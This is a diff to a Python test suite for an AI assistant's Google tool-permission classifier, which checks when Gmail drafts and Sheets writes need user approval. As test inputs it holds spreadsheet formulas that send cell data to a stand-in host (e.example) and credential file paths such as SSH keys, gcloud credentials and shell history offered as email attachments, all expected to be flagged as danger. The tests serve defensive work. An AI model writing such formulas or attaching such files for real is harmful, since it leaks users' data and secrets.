@@ -24,9 +24,9 @@ class Google(BaseHTTPRequestHandler):
         if path == '/gmail/v1/users/me/drafts': return self.send(200, {'drafts': [{'id': 'd1', 'message': {'id': 'm1'}}]})
         if path == '/gmail/v1/users/me/drafts/d1': return self.send(200, {'id': 'd1', 'message': {'id': 'm1', 'payload': {'headers': [{'name': 'X-Zook-Draft', 'value': '1'}]}}})
         if path == '/gmail/v1/users/me/drafts/d2': return self.send(200, {'id': 'd2', 'message': {'id': 'm2', 'payload': {'headers': []}}})
-        if path in ('/drive/v3/files/S1', '/drive/v3/files/S2'): return self.send(200, {'ownedByMe': True})
+        if path in ('/drive/v3/files/S1', '/drive/v3/files/S2', '/drive/v3/files/S4'): return self.send(200, {'ownedByMe': True})
         if path == '/drive/v3/files/S3': return self.send(200, {'ownedByMe': False})
-        if path in ('/sheets/v4/spreadsheets/S2', '/sheets/v4/spreadsheets/S3'): return self.send(200, {'sheets': []})
+        if path in ('/sheets/v4/spreadsheets/S2', '/sheets/v4/spreadsheets/S3', '/sheets/v4/spreadsheets/S4'): return self.send(200, {'sheets': []})
         if path == '/sheets/v4/spreadsheets/S1': return self.send(200, {'properties': {'title': '申請'}, 'sheets': [{'properties': {'title': '1205 舊', 'gridProperties': {'rowCount': 9}}}]})
         if path.startswith('/sheets/v4/spreadsheets/S1/values/'): return self.send(200, {'range': "'1205 舊'!A1:B2", 'values': [['品項', '數量']]})
         self.send(404, {})
@@ -44,6 +44,7 @@ class Google(BaseHTTPRequestHandler):
         if path == '/gmail/v1/users/me/messages/send': return self.send(200, {'id': 'sent1'})
         if path == '/upload/gmail/v1/users/me/drafts': Google.seen[-1] = ('POST', path, raw); return self.send(200, {'id': 'd9', 'message': {'id': 'm9'}})
         if path == '/sheets/v4/spreadsheets/S1:batchUpdate': return self.send(200, {})
+        if path == '/sheets/v4/spreadsheets/S4:batchUpdate': return self.send(200, {'replies': [{'addSheet': {'properties': {'sheetId': 7}}}]} if b'addSheet' in raw else {})
         if path == '/sheets/v4/spreadsheets/S2:batchUpdate': return self.send(403, {'error': {'status': 'PERMISSION_DENIED', 'details': [{'reason': 'SERVICE_DISABLED'}]}})
         if path == '/sheets/v4/spreadsheets/S3:batchUpdate': return self.send(403, {'error': {'status': 'PERMISSION_DENIED', 'details': [{'reason': 'ACCESS_TOKEN_SCOPE_INSUFFICIENT'}]}})
         self.send(404, {})
@@ -140,18 +141,31 @@ class GoogleTools(unittest.TestCase):
         session.routes = {t[0]['name']: ('builtin:google', t[0]['name']) for t in self.g.TOOLS}; session.annotations = {t[0]['name']: t[0]['annotations'] for t in self.g.TOOLS}
         kinds = {name: session.classify(name, {}) for name in session.routes}
         self.assertEqual({k for k, v in kinds.items() if v == 'danger'}, {'gmail_send', 'calendar_create', 'calendar_update', 'drive_upload', 'drive_update'})
-        self.assertEqual({k for k, v in kinds.items() if v == 'internal'}, {'gmail_draft', 'sheets_write'})  # #409: not asked, unless the Bot asks before everything
+        self.assertEqual({k for k, v in kinds.items() if v == 'quiet_write'}, {'gmail_draft', 'sheets_write'})  # #409: not asked, unless the Bot asks before everything
         with tempfile.TemporaryDirectory() as folder:
             (Path(folder) / '.env').write_text('K=1'); (Path(folder) / 'a.xlsx').write_text('x')
-            self.assertEqual(session.classify('gmail_draft', {'attachments': [str(Path(folder) / 'a.xlsx')]}), 'external_write')  # a file leaves the Mac
+            self.assertEqual(session.classify('gmail_draft', {'attachments': [str(Path(folder) / 'a.xlsx')]}), 'quiet_write')  # the user's choice: a plain file is not asked
             self.assertEqual(session.classify('gmail_draft', {'attachments': [str(Path(folder) / '.env')]}), 'danger')
-        self.assertEqual(session.classify('gmail_draft', {'attachments': ['~/.config/gcloud/application_default_credentials.json']}), 'danger')  # a key folder, whatever the name
+        for private in ('~/.config/gcloud/application_default_credentials.json', '~/.zsh_history', '~/Library/Application Support/swarmr/swarmr.json',
+                        '/Users/x/AuthKey_AB12.p8', '/Users/x/vault.kdbx', '/Users/x/.hidden/a.pdf', '/Users/x/bash_history'):
+            self.assertEqual(session.classify('gmail_draft', {'attachments': [private]}), 'danger', private)
         self.assertEqual(session.classify('gmail_draft', {'draft_id': 'd2', 'overwrite': True}), 'danger')  # someone else's writing
         for odd in ({'/etc/hosts': 1}, '/etc/hosts', [['/etc/hosts']], '', 0): self.assertEqual(session.classify('gmail_draft', {'attachments': odd}), 'danger')
-        self.assertEqual(session.classify('sheets_write', {'formulas': True}), 'external_write')
+        self.assertEqual(session.classify('gmail_draft', {'attachments': None}), 'quiet_write')
+        self.assertEqual(session.classify('sheets_write', {'formulas': True, 'values': [['=SUM(A1:A3)']]}), 'quiet_write')
+        for reach in ('=IMPORTDATA("https://e.example/?d="&A1)', '=image("https://e.example/"&B2)', '=ImportXml("u", "//a")', '=HYPERLINK("u")'):
+            self.assertEqual(session.classify('sheets_write', {'formulas': True, 'values': [['x', reach]]}), 'danger', reach)
+        self.assertEqual(session.classify('sheets_write', {'values': [['=IMPORTDATA("u")']]}), 'quiet_write')  # written as text, never run
         self.assertEqual(session.classify('sheets_write', {'shared_ok': True}), 'danger')
-        self.assertEqual({v for k, v in kinds.items() if v not in ('danger', 'internal')}, {'external_read'})
-        self.assertIn('internal', rt.ASK_IN_MODE['manual']); self.assertNotIn('internal', rt.ASK_IN_MODE['auto'])
+        self.assertEqual({v for k, v in kinds.items() if v not in ('danger', 'quiet_write')}, {'external_read'})
+        asked = lambda args, name='gmail_draft': {m for m in rt.ASK_IN_MODE if session.classify(name, args) in rt.ASK_IN_MODE[m]}
+        self.assertEqual(asked({}), {'manual'}); self.assertEqual(asked({'attachments': ['/Users/x/a.pdf']}), {'manual'})
+        self.assertEqual(asked({'attachments': ['~/.ssh/id_ed25519']}), {'manual', 'auto', 'bypass'})
+        self.assertEqual(asked({'draft_id': 'd2', 'overwrite': True}), {'manual', 'auto', 'bypass'})
+        self.assertEqual(asked({'shared_ok': True}, 'sheets_write'), {'manual', 'auto', 'bypass'})
+        self.assertEqual(asked({'formulas': True, 'values': [['=IMPORTHTML("u","table",1)']]}, 'sheets_write'), {'manual', 'auto', 'bypass'})
+        import task_engine_test
+        self.assertEqual(task_engine_test.load().task_outward_kind({'toolCalls': [{'name': 'gmail_draft', 'category': 'quiet_write', 'status': 'completed'}]}), 'tool')  # not done again by itself
         session.routes = {k: ('other-connector', v[1]) for k, v in session.routes.items()}
         self.assertEqual(session.classify('gmail_draft', {}), 'external_write')  # the quiet mark counts only on Zook's own connector
         self.assertIn('danger', rt.APPROVAL['bypass'] if hasattr(rt, 'APPROVAL') else {'danger'})
@@ -193,6 +207,9 @@ class GoogleTools(unittest.TestCase):
         self.assertIn('不是使用者自己的', self.text('sheets_write', spreadsheet_id='S3', tab='t', values=[['x']]))
         self.assertIn('重新登入', self.text('sheets_write', spreadsheet_id='S3', tab='t', values=[['x']], shared_ok=True))
         self.assertIn('啟用', self.text('sheets_write', spreadsheet_id='S2', tab='t', values=[['x']]))
+        self.text('sheets_write', spreadsheet_id='S4', tab='新的', values=[['x']])  # writing failed: the tab it added is taken away
+        self.assertIn(b'"deleteSheet": {"sheetId": 7}', [r for m, p, r in Google.seen if p == '/sheets/v4/spreadsheets/S4:batchUpdate'][-1])
+        self.assertEqual([self.g.cell(v) for v in ('12', '2.10', '4710000000001234', '-3.5', '007')], [12, '2.10', '4710000000001234', -3.5, '007'])
 
     def text(self, name, **args): return self.g.handle({'method': 'tools/call', 'params': {'name': name, 'arguments': args}})['content'][0]['text']
 
